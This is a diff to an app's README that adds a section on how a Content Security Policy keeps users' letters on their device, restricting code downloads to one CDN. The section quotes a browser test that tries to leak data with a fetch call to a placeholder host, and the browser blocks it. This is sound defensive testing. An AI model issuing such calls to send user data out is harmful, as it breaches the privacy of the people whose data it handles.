@@ -31,6 +31,15 @@ Many apps now explain letters with AI, but they upload your letter (with your So
 | Where answers come from | Rules you can read in [`src/`](src), with every fact linked to the sentence it came from. Dates are computed in code, never guessed by a language model. |
 | Runs on | Any modern phone or computer. No GPU, no AI model download. |
 
+## How the privacy is enforced
+
+"Nothing leaves your device" is enforced by the browser, not just promised. The page sets a
+[Content Security Policy](https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP) that lets it download code only
+from `cdn.jsdelivr.net` (the text-recognition and PDF libraries, at pinned versions) and **forbids sending data
+anywhere else**. Our browser test uploads a photo, reads it, then tries `fetch("https://example.com/?leak=1")` from
+the page, and the browser refuses. Read-aloud uses only voices that run on the device, because some browsers'
+online voices send the text to a server. Nothing is stored either: close the tab and the letter is gone.
+
 ## Use it
 
 Open `index.html` through any static web server:
